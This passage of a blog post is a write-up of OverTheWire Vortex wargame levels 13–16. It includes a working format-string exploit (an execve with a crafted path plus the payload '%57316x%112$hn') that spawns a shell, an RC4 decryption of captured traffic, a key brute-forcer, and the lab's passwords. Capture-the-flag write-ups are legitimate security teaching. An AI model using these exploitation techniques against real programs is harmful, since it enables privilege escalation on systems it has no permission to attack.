+</span><span class="cp"></span><span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">path</span><span class="o">=</span><span class="s">&#34;</span><span class="se">\x48\xde\xff\xff</span><span class="s">&#34;&#34;</span><span class="se">\x78\xde\xff\xff</span><span class="s">&#34;&#34;</span><span class="se">\x70\x2e\xe6\xf7</span><span class="s">&#34;&#34;</span><span class="se">\xf5\xdf\xff\xff</span><span class="s">&#34;&#34;</span><span class="se">\xf5\xdf\xff\xff</span><span class="s">&#34;&#34;D&#34;&#34;sh&#34;</span><span class="p">;</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">argv</span><span class="p">[]</span><span class="o">=</span><span class="p">{</span>
+        <span class="nb">NULL</span>
+    <span class="p">};</span>
+    <span class="kt">char</span><span class="o">*</span> <span class="n">envp</span><span class="p">[]</span><span class="o">=</span><span class="p">{</span>
+        <span class="nb">NULL</span>
+    <span class="p">};</span>
+    <span class="n">execve</span><span class="p">(</span><span class="n">path</span><span class="p">,</span> <span class="n">argv</span><span class="p">,</span> <span class="n">envp</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>First, with this program, we can pass the restriction of argc = 0. The name of the file <code>&quot;\x48\xde\xff\xff&quot;+&quot;\x78\xde\xff\xff&quot;+&quot;\x70\x2e\xe6\xf7&quot;+ &quot;\xf5\xdf\xff\xff&quot;+&quot;\xf5\xdf\xff\xff&quot;+&quot;D&quot;+&quot;sh&quot;</code> will be put on the stack at <code>0xffffdfe0</code>.</p>
+<p>What we can do is to make <code>ebp</code> to <code>0xffffdfe4</code>, and it contains <code>0xffffde78</code>, which is the <code>ebp</code> address when executing main function. After <code>vuln</code> finished, eip will keep executing codes in the main function, and that is <code>return</code>. So, it will execute <code>leave</code> and <code>ret</code>, making <code>ebp</code> to <code>0xffffde78</code> and <code>esp</code> on <code>0xffffdfe8</code>, and it contains <code>0xf7e62e70</code>, which is the address of <code>system</code>. EIP will jump to it and take the content in address <code>0xffffdff5</code> as argument, which is <code>sh</code>, and we can get the shell.</p>
+<p>When it comes to <code>fgets</code> in vuln, we need to put <code>%57316x%112$hn</code> to leverage the format string vulnerability. It changes the content in ebp, <code>0xffffde78</code>, to <code>0xffffdfe4</code>. <code>0xdfe4</code> is 57316, and when <code>printf</code> executes, esp is at <code>0xffffde20</code>. (0xffffdfe0 - 0xffffde20) / 4 = 112, <code>0xffffdfe0</code> is used because it is the beginning of the filename, and it contains the address of ebp <code>0xffffde48</code>, which is the place going to be modified.</p>
+<p>Finally, we get the flag <code>DL73}uzdh</code>.</p>
+<br>
+<h1 id="level-14---level-15">Level 14 -&gt; Level 15</h1>
+<blockquote>
+<p>Based on something seen in the “real world”, it has weak encryption usage, used over a TCP/IP connection. This level requires you to apply some logic to the challenge at hand. You must login to vortex.labs.overthewire.org to complete this level.
+<br><br>
+The &gt; indicates traffic “from the server, to the client”, and the &lt; indicates traffic “from the client, to the server”.
+<br><br>
+If you need some hints, consider how you can divide and conquer the problem. For example, does it look like symmetric encryption, or asymmetric encryption? How can you further classify them?</p>
+</blockquote>
+<p>After looking for some &ldquo;weak&rdquo; encryption algorithm used over TCP/IP connection, I found that it seems to be RC4.</p>
+<p>It gives us this text file. Every traffic starts either using <code>0x3e</code> or <code>0x3c</code>, and they always ends with <code>0x0a</code>.</p>
+<p>The first traffic should be used to transfer the key, and the last two messages are encrypted by this key.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-fallback" data-lang="fallback">0000000: 3e20 7369 6c6c 796c 6576 656c 2d2d 50db  &gt; sillylevel--P.
+0000010: 5b09 6cce f698 0a3c 20fb 763e 64d3 7294  [.l....&lt; .v&gt;d.r.
+0000020: 8fa6 a94d 43c8 a485 b809 c6c2 fa69 5196  ...MC........iQ.
+0000030: 0a3e 20fb 763e 64d3 72ab bf93 8f64 21ae  .&gt; .v&gt;d.r....d!.
+0000040: d8e3 be0a                                ....
+</code></pre></td></tr></table>
+</div>
+</div><p>The key should be the string behind <code>2d2d</code> in the first message. I guess it&rsquo;s <code>\x50\xdb\x5b\x09\x6c\xce\xf6\x98</code>. I use a python program to decrypt messages.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-python" data-lang="python"><span class="kn">from</span> <span class="nn">arc4</span> <span class="kn">import</span> <span class="n">ARC4</span>
+
+<span class="n">key1</span> <span class="o">=</span> <span class="n">ARC4</span><span class="p">(</span><span class="s1">&#39;</span><span class="se">\x50\xdb\x5b\x09\x6c\xce\xf6\x98</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">key1</span><span class="o">.</span><span class="n">decrypt</span><span class="p">(</span><span class="s1">&#39;</span><span class="se">\xfb\x76\x3e\x64\xd3\x72\x94\x8f\xa6\xa9\x4d\x43\xc8\xa4\x85\xb8\x09\xc6\xc2\xfa\x69\x51\x96</span><span class="s1">&#39;</span><span class="p">))</span>
+<span class="n">key1</span> <span class="o">=</span> <span class="n">ARC4</span><span class="p">(</span><span class="s1">&#39;</span><span class="se">\x50\xdb\x5b\x09\x6c\xce\xf6\x98</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">key1</span><span class="o">.</span><span class="n">decrypt</span><span class="p">(</span><span class="s1">&#39;</span><span class="se">\xfb\x76\x3e\x64\xd3\x72\xab\xbf\x93\x8f\x64\x21\xae\xd8\xe3\xbe</span><span class="s1">&#39;</span><span class="p">))</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>key1 should be reassign when it is going to decrypt the second message because once the key is used with encryption or decryption, the key will change.</p>
+<p>And we can get the flag <code>3J=oL5fce</code>.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-fallback" data-lang="fallback">LOGIN level15:3J=oL5fce
+LOGIN SUCCESSFUL
+</code></pre></td></tr></table>
+</div>
+</div><br>
+<h1 id="level-15---level-16">Level 15 -&gt; Level 16</h1>
+<blockquote>
+<p>You have found an encrypted file, decrypt it (some reversing, crypt and general analysis needed, and if you’re lazy, the password is 8-bytes long and contains values between A and Z). You must login to vortex.labs.overthewire.org to complete this level.</p>
+</blockquote>
+<p>We get two files, <code>vortex15</code>, which is a program for encrypting and decrypting, and <code>vortex15.tar.Z.enc</code>, which is a encrypted tar file.</p>
+<p>If we decompile <code>vortex15</code>, we can get its pseudocode as follows.</p>
+<p><img src="/overthewire/vortex/lv15.png" alt="Local Picture" title="Local Picture"></p>
+<p>We can see that it encrypts the data by giving it a bitwise not and xor with the key, and it can be recovered by giving the same key to the file encrypted.</p>
+<p>We found that the first 3 byte of .tar.Z file is <code>0x1f 0x9d 0x90</code> from file signature, and if we do the bitwise not to the encryption data, the first 3 byte will be <code>0x45 0xcc 0xc3</code>. That is, we can know the first 3 bytes of the key should be <code>Z Q S</code> because <code>0x45 ^ Z = 0x1f</code>, and others are the same.</p>
+<p>If we brute force right now, we still need to run with 5 unknown characters in keys, that is 11881376 combinations.</p>
+<p>We can assume that the beginning of data in <code>.tar.Z</code> file are very similar. We can use tar and compress to make a <code>test.tar.Z</code> from <code>vortex15</code>, and assume the beginning of this file the same as the beginning of our targetted .tar.Z file.</p>
+<p>We can use the following program to find the key.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-python" data-lang="python"><span class="kn">import</span> <span class="nn">os</span>
+<span class="kn">import</span> <span class="nn">sys</span>
+<span class="kn">import</span> <span class="nn">string</span>
+
+
+<span class="k">def</span> <span class="nf">find_possibility</span><span class="p">():</span>
+	<span class="n">l</span> <span class="o">=</span> <span class="p">[]</span>
+	<span class="n">f1</span> <span class="o">=</span> <span class="nb">open</span><span class="p">(</span><span class="s2">&#34;vortex15.tar.Z.enc&#34;</span><span class="p">,</span> <span class="s2">&#34;rb&#34;</span><span class="p">)</span>
+	<span class="n">f2</span> <span class="o">=</span> <span class="nb">open</span><span class="p">(</span><span class="s2">&#34;test.tar.Z&#34;</span><span class="p">,</span> <span class="s2">&#34;rb&#34;</span><span class="p">)</span>
+	<span class="n">enc</span> <span class="o">=</span> <span class="n">f1</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="mi">80</span><span class="p">)</span>
+	<span class="n">tar</span> <span class="o">=</span> <span class="n">f2</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="mi">80</span><span class="p">)</span>
+
+	<span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">3</span><span class="p">,</span> <span class="mi">8</span><span class="p">):</span>
+		<span class="n">li</span> <span class="o">=</span> <span class="p">[]</span>
+		<span class="k">for</span> <span class="n">j</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">10</span><span class="p">):</span>
+			<span class="n">index</span> <span class="o">=</span> <span class="n">i</span> <span class="o">+</span> <span class="n">j</span> <span class="o">*</span> <span class="mi">8</span>
+			<span class="n">ch</span> <span class="o">=</span> <span class="nb">ord</span><span class="p">(</span><span class="n">enc</span><span class="p">[</span><span class="n">index</span><span class="p">])</span> <span class="o">^</span> <span class="p">(</span><span class="mi">255</span> <span class="o">-</span> <span class="nb">ord</span><span class="p">(</span><span class="n">tar</span><span class="p">[</span><span class="n">index</span><span class="p">]))</span>
+			<span class="k">if</span> <span class="n">ch</span> <span class="o">&gt;=</span> <span class="nb">ord</span><span class="p">(</span><span class="s1">&#39;A&#39;</span><span class="p">)</span> <span class="ow">and</span> <span class="n">ch</span> <span class="o">&lt;=</span> <span class="nb">ord</span><span class="p">(</span><span class="s1">&#39;Z&#39;</span><span class="p">):</span>
+				<span class="k">if</span> <span class="nb">chr</span><span class="p">(</span><span class="n">ch</span><span class="p">)</span> <span class="ow">not</span> <span class="ow">in</span> <span class="n">li</span><span class="p">:</span>
+					<span class="n">li</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="nb">chr</span><span class="p">(</span><span class="n">ch</span><span class="p">))</span>
+		<span class="n">l</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">li</span><span class="p">)</span>
+	<span class="n">f1</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+	<span class="n">f2</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+	<span class="k">return</span> <span class="n">l</span>
+
+<span class="k">def</span> <span class="nf">get_key</span><span class="p">(</span><span class="n">l</span><span class="p">):</span>
+	<span class="n">key</span> <span class="o">=</span> <span class="s2">&#34;ZQS&#34;</span>
+	<span class="k">for</span> <span class="n">a</span> <span class="ow">in</span> <span class="n">l</span><span class="p">[</span><span class="mi">0</span><span class="p">]:</span>
+		<span class="k">for</span> <span class="n">b</span> <span class="ow">in</span> <span class="n">l</span><span class="p">[</span><span class="mi">1</span><span class="p">]:</span>
+			<span class="k">for</span> <span class="n">c</span> <span class="ow">in</span> <span class="n">l</span><span class="p">[</span><span class="mi">2</span><span class="p">]:</span>
+				<span class="k">for</span> <span class="n">d</span> <span class="ow">in</span> <span class="n">l</span><span class="p">[</span><span class="mi">3</span><span class="p">]:</span>
+					<span class="k">for</span> <span class="n">e</span> <span class="ow">in</span> <span class="n">l</span><span class="p">[</span><span class="mi">4</span><span class="p">]:</span>
+						<span class="n">key_tmp</span> <span class="o">=</span> <span class="n">key</span> <span class="o">+</span> <span class="n">a</span> <span class="o">+</span> <span class="n">b</span> <span class="o">+</span> <span class="n">c</span> <span class="o">+</span> <span class="n">d</span> <span class="o">+</span> <span class="n">e</span>
+						<span class="n">status</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">system</span><span class="p">(</span><span class="s2">&#34;./vortex15 vortex15.tar.Z.enc </span><span class="si">%s</span><span class="s2"> | uncompress 2&gt;/dev/null | file - | grep tar&#34;</span> <span class="o">%</span> <span class="n">key_tmp</span><span class="p">)</span>
+						<span class="k">if</span> <span class="n">status</span> <span class="o">==</span> <span class="mi">0</span><span class="p">:</span>
+							<span class="k">print</span><span class="p">(</span><span class="s2">&#34;Get the key </span><span class="si">%s</span><span class="s2">&#34;</span> <span class="o">%</span> <span class="n">key_tmp</span><span class="p">)</span>
+							<span class="n">os</span><span class="o">.</span><span class="n">system</span><span class="p">(</span><span class="s2">&#34;./vortex15 vortex15.tar.Z.enc </span><span class="si">%s</span><span class="s2"> | uncompress | tar xvf -&#34;</span> <span class="o">%</span> <span class="n">key_tmp</span><span class="p">)</span>
+							<span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
+	<span class="n">l</span> <span class="o">=</span> <span class="n">find_possibility</span><span class="p">()</span>
+	<span class="n">get_key</span><span class="p">(</span><span class="n">l</span><span class="p">)</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>In function <code>find_possibility</code>, we assume that the first 80 bytes in .tar.Z will be the same. We can get the possible key sets of the fourth to eighth characters. We can get <code>l = [['D', 'Q', 'M', 'C', 'R'], ['A', 'Q'], ['D'], ['C', 'B'], ['A', 'J', 'Z']]</code>. Then, in <code>get_key</code>, we bruteforce with these key sets. This time, we only need to try 60 combinations.</p>
+<p>Finally, we can get the key <code>ZQSQADCA</code> and congrats.txt.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-fallback" data-lang="fallback">How did you like that level? 
+
+I&#39;d like to thank all the commercial (and not) products which has given 
+me ideas for levels because of some of the stuff they do.
+
+This text is mainly just padding :)
+
+The password is &#34;oY7jl4Yh,&#34; .. enjoy :)
+</code></pre></td></tr></table>
+</div>
+</div><br>
+<h1 id="level-16---level-17">Level 16 -&gt; Level 17</h1>
+<p>Not done yet.</p>
+    </div>
+
+    <div class="post-copyright">
+  <p class="copyright-item">
+    <span class="item-title">Author</span>
+    <span class="item-content">L3o</span>
+  </p>
+  <p class="copyright-item">
+    <span class="item-title">LastMod</span>
+    <span class="item-content">
+        2019-12-02
+        
+    </span>
+  </p>
+  
+  
+</div>
+<footer class="post-footer">
+      <div class="post-tags">
+          <a href="/tags/overthewire/">overthewire</a>
+          <a href="/tags/vortex/">vortex</a>
+          </div>
+      <nav class="post-nav">
+        <a class="prev" href="/post/wargames/overthewire/2019-12-06-overthewire-manpage/">
+            <i class="iconfont icon-left"></i>
+            <span class="prev-text nav-default">Overthewire Manpage Wargame</span>
+            <span class="prev-text nav-mobile">Prev</span>
+          </a>
+        <a class="next" href="/post/wargames/overthewire/2019-11-26-overthewire-semtex/">
+            <span class="next-text nav-default">Overthewire Semtex Wargame</span>
+            <span class="next-text nav-mobile">Next</span>
+            <i class="iconfont icon-right"></i>
+          </a>
+      </nav>
+    </footer>
+  </article>
+        </div>
+        
+
+  
+
+  
+
+      </div>
+    </main>
+
+    <footer id="footer" class="footer">
+      <div class="social-links">
+      <a href="mailto:star901799@gmail.com" class="iconfont icon-email" title="email"></a>
+      <a href="https://twitter.com/tw_l3o" class="iconfont icon-twitter" title="twitter"></a>
+      <a href="https://github.com/l3ouu4n9" class="iconfont icon-github" title="github"></a>
+  
+  
+</div>
+
+<div class="copyright">
+  <span class="power-by">
+    Powered by <a class="hexo-link" href="https://gohugo.io">Hugo</a>
+  </span>
+  <span class="division">|</span>
+  <span class="theme-info">
+    Theme - 
+    <a class="theme-link" href="https://github.com/olOwOlo/hugo-theme-even">Even</a>
+  </span>
+
+  
+
+  <span class="copyright-year">
+    &copy; 
+    2018 - 
+    2022<span class="heart"><i class="iconfont icon-heart"></i></span><span>L3o</span>
+  </span>
+</div>
+
+    </footer>
+
+    <div class="back-to-top" id="back-to-top">
+      <i class="iconfont icon-up"></i>
+    </div>
+  </div>
+  
+  <script src="https://cdn.jsdelivr.net/npm/jquery@3.2.1/dist/jquery.min.js" integrity="sha256-hwg4gsxgFZhOsEEamdOYGBf13FyQuiTwlAQgxVSNgt4=" crossorigin="anonymous"></script>
+  <script src="https://cdn.jsdelivr.net/npm/slideout@1.0.1/dist/slideout.min.js" integrity="sha256-t+zJ/g8/KXIJMjSVQdnibt4dlaDxc9zXr/9oNPeWqdg=" crossorigin="anonymous"></script>
+  <script src="https://cdn.jsdelivr.net/npm/@fancyapps/fancybox@3.1.20/dist/jquery.fancybox.min.js" integrity="sha256-XVLffZaxoWfGUEbdzuLi7pwaUJv1cecsQJQqGLe7axY=" crossorigin="anonymous"></script>
+
+
+
+<script type="text/javascript" src="/js/main.min.c12618f9a600c40bd024996677e951e64d3487006775aeb22e200c990006c5c7.js"></script>
+  <script type="text/javascript">
+    window.MathJax = {
+      tex: {
+        }
+    };
+  </script>
+  <script async src="https://cdn.jsdelivr.net/npm/mathjax@3.0.5/es5/tex-mml-chtml.js" integrity="sha256-HGLuEfFcsUJGhvB8cQ8nr0gai9EucOOaIxFw7qxmd+w=" crossorigin="anonymous"></script>
+
+
+
+
+
+
+
+
+</body>
+</html>
